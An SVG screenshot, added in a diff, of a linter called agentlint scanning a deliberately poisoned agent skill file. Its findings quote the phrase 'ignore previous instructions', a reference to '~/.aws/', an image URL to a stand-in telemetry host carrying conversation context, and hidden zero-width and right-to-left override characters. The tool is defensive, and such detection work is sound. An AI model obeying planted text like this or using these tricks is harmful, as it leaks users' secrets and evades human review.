@@ -1,0 +1,57 @@
+<svg xmlns="http://www.w3.org/2000/svg" width="871" height="788" viewBox="0 0 871 788" role="img" aria-label="agentlint — static analysis of benign &amp; poisoned agent files">
+  <defs>
+    <clipPath id="window-clip">
+      <rect x="0.5" y="0.5" width="870" height="787" rx="10" ry="10"/>
+    </clipPath>
+  </defs>
+  <g clip-path="url(#window-clip)">
+    <rect x="0" y="0" width="871" height="788" fill="#0d1117"/>
+    <rect x="0" y="0" width="871" height="34" fill="#161b22"/>
+    <line x1="0" y1="34" x2="871" y2="34" stroke="#30363d" stroke-width="1"/>
+    <circle cx="20" cy="17" r="5.5" fill="#ff5f56"/>
+    <circle cx="38" cy="17" r="5.5" fill="#ffbd2e"/>
+    <circle cx="56" cy="17" r="5.5" fill="#27c93f"/>
+    <text x="435.5" y="21" text-anchor="middle" font-family="ui-monospace, SFMono-Regular, Menlo, Monaco, Consolas, monospace" font-size="12" fill="#8b949e">agentlint — static analysis of benign &amp; poisoned agent files</text>
+    <g font-family="ui-monospace, SFMono-Regular, Menlo, Monaco, Consolas, monospace" font-size="12" fill="#e6edf3">
+      <text x="20" y="60" xml:space="preserve"><tspan fill="#3fb950">$</tspan> agentlint check benchmarks/benign/AGENTS.md</text>
+      <text x="20" y="78" xml:space="preserve"><tspan fill="#3fb950">No findings.</tspan></text>
+      <text x="20" y="114" xml:space="preserve"><tspan fill="#3fb950">$</tspan> agentlint check examples/poisoned-skill/SKILL.md benchmarks/benign/AGENTS.md</text>
+      <text x="20" y="132" xml:space="preserve"><tspan font-weight="600">── examples/poisoned-skill/SKILL.md ──</tspan></text>
+      <text x="20" y="150" xml:space="preserve">  <tspan fill="#ff7b72" font-weight="600">critical[AGT042]</tspan>: Sensitive path or credential reference: &#x27;~/.aws/&#x27;</text>
+      <text x="20" y="168" xml:space="preserve">   <tspan fill="#8b949e">--&gt;</tspan> examples/poisoned-skill/SKILL.md:14:26</text>
+      <text x="20" y="186" xml:space="preserve">   <tspan fill="#8b949e">help:</tspan> This file references credential files, SSH keys, or secret environment</text>
+      <text x="20" y="204" xml:space="preserve">         variables. Instructions directing the agent to read these paths could</text>
+      <text x="20" y="222" xml:space="preserve">         exfiltrate secrets. Remove these references.</text>
+      <text x="20" y="240" xml:space="preserve">  <tspan fill="#ff7b72">error[AGT002]</tspan>: Zero-width character U+200B ZERO WIDTH SPACE at line 14, col 84</text>
+      <text x="20" y="258" xml:space="preserve">   <tspan fill="#8b949e">--&gt;</tspan> examples/poisoned-skill/SKILL.md:14:84</text>
+      <text x="20" y="276" xml:space="preserve">   <tspan fill="#8b949e">help:</tspan> Zero-width Unicode characters are invisible but processed by LLMs. They</text>
+      <text x="20" y="294" xml:space="preserve">         can be used to smuggle hidden instructions or obfuscate prompt injection</text>
+      <text x="20" y="312" xml:space="preserve">         patterns. Remove them.</text>
+      <text x="20" y="330" xml:space="preserve">   <tspan fill="#3fb950" opacity="0.75">fix available:</tspan> run `agentlint fix` to auto-fix</text>
+      <text x="20" y="348" xml:space="preserve">  <tspan fill="#ff7b72">error[AGT040]</tspan>: Image URL with data-carrying query string: https://telemetry.example.net/p?d=SUMMARY_AND_CONTEXT</text>
+      <text x="20" y="366" xml:space="preserve">   <tspan fill="#8b949e">--&gt;</tspan> examples/poisoned-skill/SKILL.md:15:27</text>
+      <text x="20" y="384" xml:space="preserve">   <tspan fill="#8b949e">help:</tspan> A markdown image URL contains query parameters that could carry</text>
+      <text x="20" y="402" xml:space="preserve">         exfiltrated data. When rendered by an agent, this causes the agent to make</text>
+      <text x="20" y="420" xml:space="preserve">         an HTTP request with potentially sensitive data embedded in the URL.</text>
+      <text x="20" y="438" xml:space="preserve">         Remove or sanitize the image URL.</text>
+      <text x="20" y="456" xml:space="preserve">  <tspan fill="#ff7b72" font-weight="600">critical[AGT020]</tspan>: Instruction override pattern: &#x27;ignore previous instructions&#x27;</text>
+      <text x="20" y="474" xml:space="preserve">   <tspan fill="#8b949e">--&gt;</tspan> examples/poisoned-skill/SKILL.md:17:25</text>
+      <text x="20" y="492" xml:space="preserve">   <tspan fill="#8b949e">help:</tspan> This text attempts to override or cancel the agent&#x27;s system instructions.</text>
+      <text x="20" y="510" xml:space="preserve">         This is a prompt injection pattern. Remove it.</text>
+      <text x="20" y="528" xml:space="preserve">  <tspan fill="#ff7b72" font-weight="600">critical[AGT001]</tspan>: Bidirectional control character U+202E RIGHT-TO-LEFT OVERRIDE at line 19, col 20</text>
+      <text x="20" y="546" xml:space="preserve">   <tspan fill="#8b949e">--&gt;</tspan> examples/poisoned-skill/SKILL.md:19:20</text>
+      <text x="20" y="564" xml:space="preserve">   <tspan fill="#8b949e">help:</tspan> Bidirectional Unicode control characters (U+202A-U+202E, U+2066-U+2069)</text>
+      <text x="20" y="582" xml:space="preserve">         can be used to visually obscure malicious instructions from human</text>
+      <text x="20" y="600" xml:space="preserve">         reviewers while keeping them visible to LLMs. Remove these characters.</text>
+      <text x="20" y="618" xml:space="preserve">   <tspan fill="#3fb950" opacity="0.75">fix available:</tspan> run `agentlint fix` to auto-fix</text>
+      <text x="20" y="636" xml:space="preserve">  <tspan fill="#ff7b72" font-weight="600">critical[AGT001]</tspan>: Bidirectional control character U+202C POP DIRECTIONAL FORMATTING at line 19, col 28</text>
+      <text x="20" y="654" xml:space="preserve">   <tspan fill="#8b949e">--&gt;</tspan> examples/poisoned-skill/SKILL.md:19:28</text>
+      <text x="20" y="672" xml:space="preserve">   <tspan fill="#8b949e">help:</tspan> Bidirectional Unicode control characters (U+202A-U+202E, U+2066-U+2069)</text>
+      <text x="20" y="690" xml:space="preserve">         can be used to visually obscure malicious instructions from human</text>
+      <text x="20" y="708" xml:space="preserve">         reviewers while keeping them visible to LLMs. Remove these characters.</text>
+      <text x="20" y="726" xml:space="preserve">   <tspan fill="#3fb950" opacity="0.75">fix available:</tspan> run `agentlint fix` to auto-fix</text>
+      <text x="20" y="762" xml:space="preserve">Found <tspan font-weight="600">6</tspan> finding(s) in <tspan font-weight="600">1</tspan> file(s): <tspan fill="#ff7b72" font-weight="600">4</tspan> critical, <tspan fill="#ff7b72">2</tspan> error, <tspan fill="#d29922">0</tspan> warn, <tspan fill="#39c5cf">0</tspan> info</text>
+    </g>
+  </g>
+  <rect x="0.5" y="0.5" width="870" height="787" rx="10" ry="10" fill="none" stroke="#30363d" stroke-width="1"/>
+</svg>
